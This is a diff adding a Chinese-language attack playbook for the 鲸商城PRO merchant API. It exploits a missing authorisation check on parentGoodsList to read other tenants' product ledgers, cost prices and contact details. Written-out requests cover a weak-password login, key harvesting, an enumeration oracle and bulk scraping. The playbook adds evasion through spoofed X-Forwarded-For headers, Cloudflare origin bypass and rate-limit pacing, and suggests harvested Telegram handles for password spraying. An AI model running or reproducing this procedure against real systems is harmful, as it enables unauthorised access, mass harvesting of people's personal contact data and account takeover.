@@ -1,0 +1,130 @@
+# 鲸商城PRO 商户端 parentGoodsList —— 按 agent_key 定向跨租户读任意货源商台账
+
+前置：任一有效商户 Merchant-Token；直连源站（--noproxy '*' + --resolve + X-Forwarded-Host: <站点主域>）；
+逐发随机 X-Forwarded-For，间隔 >=3.6s。多租户商城（ThinkPHP 8），入口 /index.php/merchantApi/MyParent/。
+
+## 0) 取会话（弱口令，见 kb 801）
+
+POST /index.php/merchantApi/user/login HTTP/1.1
+Host: <HOST>
+Content-Type: application/json
+X-Forwarded-For: <随机公网IP>
+True-Client-IP: <随机公网IP>
+
+{"username":"<merchant>","password":"<口令>"}
+
+-> 200 {"code":1,"msg":"登录成功","data":{"merchant_token":"<REDACTED>"}}
+
+## 1) 键来源：自己的上级关系表 = agent_key 字典
+
+POST /index.php/merchantApi/MyParent/userList HTTP/1.1
+Host: <HOST>
+Merchant-Token: <REDACTED>
+X-Forwarded-Host: <站点主域>
+Content-Type: application/json
+
+{"current":1,"pageSize":100}
+
+-> 200 / 42648B（示例）
+   {"code":1,"data":{"total":149,"list":[
+     {"user":{"id":84,"agent_key":"<AGENT_KEY_1>",
+              "link":"http://<HOST>/shop/<SHOP_TOKEN>"}},
+     {"user":{"id":1091,"agent_key":"<AGENT_KEY_2>", ...}},
+     ...]}}
+
+判定：每行 user.agent_key 即下一步形参。该字段常等于该货源商公开昵称
+（昵称里带 @XXXX 的，agent_key 通常就是 XXXX），因此从店铺页/聊天记录拿到的昵称也能直接反推。
+翻页 current=1..N，直到累计行数等于 total。
+
+## 2) 定向读取任意货源商的完整商品目录 + 联系方式
+
+POST /index.php/merchantApi/MyParent/parentGoodsList HTTP/1.1
+Host: <HOST>
+Merchant-Token: <REDACTED>
+X-Forwarded-Host: <站点主域>
+Content-Type: application/json
+
+{"agent_key":"<目标货源商KEY>","current":1,"pageSize":5}
+
+-> 200 / 9443B（示例）
+   {"code":1,"msg":"success","data":{
+     "total":79,
+     "list":[
+       {"id":<goods_id>,
+        "goods_key":"<GOODS_KEY>",
+        "name":"<商品名>",
+        "description":"<商品描述>",
+        "price":<售价>,
+        "cost_price":<成本价>,
+        "agent_price1":<代理价1>,
+        "agent_price2":<代理价2>,
+        "agent_price3":<代理价3>,
+        "stock_count":<库存>,
+        "user":{"id":<他人uid>,
+                "nickname":"<店铺昵称>",
+                "contact_qq":"飞机 @<REDACTED>",
+                "contact_mobile":"<REDACTED>",
+                "contact_wechat":"<REDACTED>",
+                "link":"http://<HOST>/shop/<他人店铺token>"}},
+       ...]}}
+
+翻页要点：pageSize 可能被服务端截断，以「累计条数 == data.total」为拉全标准。
+
+## 3) 负控 / 存在性 oracle（必须做）
+
+同一接口投一个不存在的 key：
+
+{"agent_key":"zzbogus61100","current":1,"pageSize":5}
+
+-> 200 / 70B
+   {"code":0,"msg":"没有找到货源商","data":null}
+
+=> code=1（大 total）与 70B「没有找到货源商」构成稳定真假二分：
+   既排除静态页/泛匹配，也可直接当 agent_key 空间的枚举 oracle。
+
+## 4) 「无关系也能读」的控制实验（定级关键）
+
+记录调用者自己的 uid 与已知上游关系集合，再读一个不在该集合内的货源商 key。
+
+本目标实测：调用者 uid=1110 的上级关系只有 {84,1091}，但同 token 成功读取
+
+| agent_key | 目标 uid | 回显 | 与调用者关系 |
+|---|---|---|---|
+| <KEY_A> | 1101 | 200/4361B total=20 | 无 |
+| <KEY_B> | 1104 | 200/6965B total=31 | 无 |
+| <KEY_C> | 164  | 200/2946B total=2  | 无 |
+| BC2296  | 587  | 200/9443B total=79 | 无 |
+| <KEY_D> | 1084 | 200/8553B total=10 | 无 |
+
+另一 token（uid=73）用自己 userList 里的 key 读 1091 → total=64、1110 → total=40，
+两页均回吐 contact_qq（形如「飞机@<号>」）。
+=> 服务端不校验调用者与 agent_key 属主的上下级关系，属认证后水平越权（跨租户读）。
+
+## 5) 批量姿势
+
+1. userList 全量取 agent_key → 去重入 keys.txt（并可跨多个商户 token 滚动扩张，关系表互不重叠）。
+2. 逐 key POST parentGoodsList，每发随机 X-Forwarded-For、sleep 3.6s。
+3. 只落盘判据字段（total / goods_key / user.id）与去重统计；联系方式脱敏后再入知识库。
+
+## 6) 与 kb 1414 的关系（不同端点，勿混为一谈）
+
+- kb 1414：MyParent/searchGoodsList 空过滤 → 一次拉全站 14000+ 商品行 + GoodsPool/list 货源池。
+- 本条：MyParent/parentGoodsList 按 agent_key 定向单店读，键来自 MyParent/userList，
+  且带 70B 存在性 oracle。
+- 组合用法：1414 先拿全站大盘 → 本条按店补全缺失字段/确认某店是否仍在线（oracle）。
+
+## 7) 常见失败原因
+
+- 401 /「请先登录」：头名应为 Merchant-Token（非 Bearer、非 Cookie）；或 token 跨域不通用
+  （镜像域 m.* 的 token 打主站可能失效，回原域重登）。
+- 全部 key 回 70B「没有找到货源商」：key 取值错（大小写/空格/多带了 @），
+  或该版本形参改用 uid —— 一律以 userList 原值为准，不要手拼。
+- total 恒等于自身商品数：该版本已按关系加作用域，阴性结论，不要硬报。
+- 403 / CF 挑战页：走了系统代理，加 --noproxy '*' 并用 --resolve 钉源站。
+- 「操作频繁」/ CF 1015：间隔不足，≥3.6s/发 + 逐发随机 XFF。
+
+## 8) 边界与后续
+
+纯读型，不含口令/私钥，不产生写操作或权限提升。
+返回的店铺 link(/shop/<token>) 可接 kb 751（未授权读商品/卡密）；
+contact_qq 形态「飞机 @号」可作口令喷洒候选（该站实测存在口令=飞机号的账号，见 kb 801）。
